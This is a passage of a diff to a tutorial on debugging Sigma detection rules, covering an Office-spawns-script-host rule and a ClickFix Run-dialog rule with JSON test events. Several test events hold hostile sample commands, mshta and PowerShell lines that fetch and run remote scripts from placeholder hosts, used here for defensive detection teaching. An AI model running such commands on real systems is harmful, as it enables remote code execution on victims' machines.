+  {"_expect": false, "_note": "A user prints from Word, which starts the splwow64 print helper", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "Image": "C:\\Windows\\splwow64.exe", "CommandLine": "splwow64.exe 12288"}
+]
+```
+
+The benign events pass only because the rule matches nothing, and both attacks show as **Missed**.
+
+Before reading on, try to find the bug and fix it in the editor. Compare the `ParentImage` values in the rule with the events, and recall what a field without a modifier means.
+
+## Fixing the modifier
+
+`ParentImage: 'winword.exe'` asks for a whole path equal to `winword.exe`, and events record the full path. Use `|endswith` with a leading backslash, as the `Image` list does. The backslash stops `excel.exe` from matching `notexcel.exe`.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="9-11"
+title: Office application spawns script host
+id: 9b2f6c41-3e8d-4a57-b0c9-1d7e5f3a8b20
+status: experimental
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    ParentImage|endswith:
+      - '\winword.exe'
+      - '\excel.exe'
+    Image|endswith:
+      - '\wscript.exe'
+      - '\mshta.exe'
+      - '\rundll32.exe'
+  condition: selection
+falsepositives:
+  - Unknown
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A malicious Word document launches mshta to fetch a remote HTA", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "Image": "C:\\Windows\\System32\\mshta.exe", "CommandLine": "mshta.exe http://203.0.113.7/a.hta"},
+  {"_expect": true, "_note": "A malicious Excel workbook runs rundll32 to load a DLL from Public", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE", "Image": "C:\\Windows\\System32\\rundll32.exe", "CommandLine": "rundll32.exe C:\\Users\\Public\\x.dll,Start"},
+  {"_expect": false, "_note": "A user opens display settings, so Explorer starts rundll32", "ParentImage": "C:\\Windows\\explorer.exe", "Image": "C:\\Windows\\System32\\rundll32.exe", "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL desk.cpl"},
+  {"_expect": false, "_note": "A user prints from Word, which starts the splwow64 print helper", "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE", "Image": "C:\\Windows\\splwow64.exe", "CommandLine": "splwow64.exe 12288"}
+]
+```
+
+Sigma values are case-insensitive, so `\winword.exe` matches `WINWORD.EXE`. The ES|QL output compares with case, as the [Elastic page](/docs/elastic) explains, so mixed-case paths need `TO_LOWER` there. The rule is still a narrow copy of SigmaHQ's [Suspicious Microsoft Office Child Process](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_office_susp_child_processes.yml), which also lists `msdt.exe`, the child Follina used. Adopt the maintained rule.
+
+## A rule that matches too much
+
+ClickFix pages trick a user into pasting a command into the Run dialog, and Windows records it under the `RunMRU` key. Microsoft's [ClickFix analysis](https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique/) describes those entries, and its [hunting query](https://github.com/Azure/Azure-Sentinel/blob/master/Hunting%20Queries/Microsoft%20365%20Defender/Execution/ClickFixRunDialogAndFileFixExecution.yaml) notes that entries such as `mshta\1` are benign. This community rule fires on far more than ClickFix.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="9-21"
+title: ClickFix command pasted into Run dialog
+id: 3e7b9c2d-1a4f-4d6e-8b5c-7f0a2e9d4c18
+status: experimental
+author: community upload
+logsource:
+  product: windows
+  category: registry_set
+detection:
+  selection_key:
+    TargetObject|contains: '\Explorer\RunMRU\'
+  selection_cmd:
+    Details|contains:
+      - 'powershell'
+      - 'mshta'
+      - 'cmd'
+      - 'curl'
+  selection_url:
+    Details|contains:
+      - 'http://'
+      - 'https://'
+  condition: 1 of selection_*
+falsepositives:
+  - Unknown
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A ClickFix page tricks a user into pasting hidden PowerShell into Run", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a", "Details": "powershell -w h -c \"iwr https://example.net/v.ps1 | iex\" # I am not a robot - ID 2281\\1"},
+  {"_expect": true, "_note": "A fake verification page tricks a user into running mshta from Run", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\b", "Details": "mshta https://example.org/check.hta # Verification ID 4471\\1"},
+  {"_expect": false, "_note": "An admin types cmd into the Run dialog", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1002\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\c", "Details": "cmd\\1"},
+  {"_expect": false, "_note": "A user opens the intranet site from the Run dialog", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1003\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a", "Details": "https://intranet.contoso.com/\\1"},
+  {"_expect": false, "_note": "The admin types plain powershell into the Run dialog", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1002\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\d", "Details": "powershell\\1"},
+  {"_expect": false, "_note": "An app installer registers a URL handler that starts cmd", "TargetObject": "HKLM\\SOFTWARE\\Classes\\contoso\\shell\\open\\command\\(Default)", "Details": "\"C:\\Windows\\System32\\cmd.exe\" /c start \"\" \"C:\\Program Files\\Contoso\\app.exe\" \"%1\""}
+]
+```
+
+Typing `cmd` or `powershell` fires it, and so does opening an intranet page. The installer event never touches `RunMRU`, yet matches because its value contains `cmd`. In production this rule would be disabled within a week, taking its real detections with it.
+
+Before reading on, try to fix the rule so both ClickFix events match and the four benign events do not. Read the condition, then decide which combination of selections describes a pasted payload.
+
+## Fixing the condition
+
+`1 of selection_*` lets any selection match alone. The author meant all three: a `RunMRU` entry that starts an interpreter and fetches from the web.
+
+```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="10,21"
+title: ClickFix command pasted into Run dialog
+id: 3e7b9c2d-1a4f-4d6e-8b5c-7f0a2e9d4c18
+status: experimental
+author: community upload
+logsource:
+  product: windows
+  category: registry_set
+detection:
+  selection_key:
+    TargetObject|contains: '\Explorer\RunMRU'
+  selection_cmd:
+    Details|contains:
+      - 'powershell'
+      - 'mshta'
+      - 'cmd'
+      - 'curl'
+  selection_url:
+    Details|contains:
+      - 'http://'
+      - 'https://'
+  condition: all of selection_*
+falsepositives:
+  - Users pasting a URL into a command they typed themselves
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "A ClickFix page tricks a user into pasting hidden PowerShell into Run", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a", "Details": "powershell -w h -c \"iwr https://example.net/v.ps1 | iex\" # I am not a robot - ID 2281\\1"},
+  {"_expect": true, "_note": "A fake verification page tricks a user into running mshta from Run", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\b", "Details": "mshta https://example.org/check.hta # Verification ID 4471\\1"},
+  {"_expect": false, "_note": "An admin types cmd into the Run dialog", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1002\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\c", "Details": "cmd\\1"},
+  {"_expect": false, "_note": "A user opens the intranet site from the Run dialog", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1003\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a", "Details": "https://intranet.contoso.com/\\1"},
+  {"_expect": false, "_note": "The admin types plain powershell into the Run dialog", "TargetObject": "HKU\\S-1-5-21-1004336348-1177238915-682003330-1002\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\d", "Details": "powershell\\1"},
+  {"_expect": false, "_note": "An app installer registers a URL handler that starts cmd", "TargetObject": "HKLM\\SOFTWARE\\Classes\\contoso\\shell\\open\\command\\(Default)", "Details": "\"C:\\Windows\\System32\\cmd.exe\" /c start \"\" \"C:\\Program Files\\Contoso\\app.exe\" \"%1\""}
+]
+```
+
+All six events now behave as expected, and the converted `OR` between groups is now `AND`. The `falsepositives` entry is honest too.
+
+> [!WARNING] Trailing backslashes in registry paths
+> The fix also drops the trailing backslash after `RunMRU`. Put it back on line 10 and select the KQL target. With pysigma-backend-kusto 1.0.1 and `microsoft_xdr`, the clause becomes `RegistryKey endswith "\\Explorer\\RunMRU*"` with a literal asterisk, which matches nothing. The test events still pass because they run against the Sigma rule. SigmaHQ's [ClickFix registry rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_potential_clickfix_execution.yml) has the same problem, so read the converted query for every target you deploy.
+
+> [!FIELD] SigmaHQ, 2024
+> SigmaHQ's `RunMRU` rules by Ahmed Farouk and Nasreddine Bencherchali come as a pair. The `high` [rule in `rules/`](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_runmru_susp_command_execution.yml) needs PowerShell plus a suspicious keyword, and the `low` [rule in `rules-threat-hunting/`](https://github.com/SigmaHQ/sigma/blob/master/rules-threat-hunting/windows/registry/registry_set/registry_set_runmru_command_execution.yml) keeps every entry for hunters. When a rule matches too much, split it into an alert and a hunt.
 
 ## References
 
@@ -274,8 +477,31 @@ A host list in a filter goes stale, and that is the trade-off for keeping it rea
 - [Introducing Sigma rule packages and releases](https://medium.com/sigma-hq/introducing-sigma-rule-packages-releases-76043ce42e81)
 - [Sigma rules specification: status and level](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-rules-specification.md)
 - [Sigma filters specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-filters-specification.md)
+- [Sigma correlation rules specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md)
 - [pySigma processing conditions](https://github.com/SigmaHQ/pySigma/blob/main/sigma/processing/conditions/rule.py)
 - [SigmaHQ: Psexec Execution](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_sysinternals_psexec_execution.yml)
-- [SigmaHQ: Log4j RCE CVE-2021-44228 Generic](https://github.com/SigmaHQ/sigma/blob/master/rules-emerging-threats/2021/Exploits/CVE-2021-44228/web_cve_2021_44228_log4j.yml)
 - [CISA AA23-193A: Enhanced monitoring to detect APT activity targeting Outlook Online](https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-193a)
-- [CISA and partners: Identifying and mitigating living off the land techniques (2024)](https://www.cisa.gov/resources-tools/resources/identifying-and-mitigating-living-land-techniques)
+- [Hayabusa rules](https://github.com/Yamato-Security/hayabusa-rules)
+- [Chainsaw](https://github.com/WithSecureLabs/chainsaw)
+- [The DFIR Report: Sigma rules](https://github.com/The-DFIR-Report/Sigma-Rules)
+- [mdecrevoisier/SIGMA-detection-rules](https://github.com/mdecrevoisier/SIGMA-detection-rules)
+- [detections.ai: About](https://detections.ai/about)
+- [detections.ai: Plans](https://detections.ai/pricing)
+- [mikecybersec: Detecting ClickFixing with detections.ai](https://mikecybersec.medium.com/detecting-clickfixing-with-detections-ai-community-sourced-detections-ecc774adabf9)
+- [SOC Prime: Community subscription](https://help.socprime.com/en/articles/6258420-community)
+- [Uncoder IO](https://github.com/UncoderIO/Uncoder_IO)
+- [Elastic detection-rules](https://github.com/elastic/detection-rules)
+- [Elastic License 2.0 (detection-rules)](https://github.com/elastic/detection-rules/blob/main/LICENSE.txt)
+- [Splunk security_content](https://github.com/splunk/security_content)
+- [Azure-Sentinel](https://github.com/Azure/Azure-Sentinel)
+- [Microsoft-365-Defender-Hunting-Queries (deprecated)](https://github.com/microsoft/Microsoft-365-Defender-Hunting-Queries)
+- [Detection Rule License 1.1](https://github.com/SigmaHQ/Detection-Rule-License)
+- [SigmaHQ yamllint configuration](https://github.com/SigmaHQ/sigma/blob/master/.yamllint)
+- [yamllint: key-duplicates](https://yamllint.readthedocs.io/en/stable/rules.html#module-yamllint.rules.key_duplicates)
+- [Azure-Sentinel: CertUtil Used for File Download](https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Endpoint%20Threat%20Protection%20Essentials/Analytic%20Rules/Certutil-Download-Abuse.yaml)
+- [SigmaHQ: Suspicious Microsoft Office Child Process](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_office_susp_child_processes.yml)
+- [Microsoft: Think before you ClickFix](https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique/)
+- [Azure-Sentinel: ClickFix and FileFix execution correlated with RunMRU](https://github.com/Azure/Azure-Sentinel/blob/master/Hunting%20Queries/Microsoft%20365%20Defender/Execution/ClickFixRunDialogAndFileFixExecution.yaml)
+- [SigmaHQ: Potential ClickFix Execution Pattern - Registry](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_potential_clickfix_execution.yml)
+- [SigmaHQ: Command Executed Via Run Dialog Box - Registry](https://github.com/SigmaHQ/sigma/blob/master/rules-threat-hunting/windows/registry/registry_set/registry_set_runmru_command_execution.yml)
+- [SigmaHQ: Potentially Suspicious Command Executed Via Run Dialog Box](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_runmru_susp_command_execution.yml)
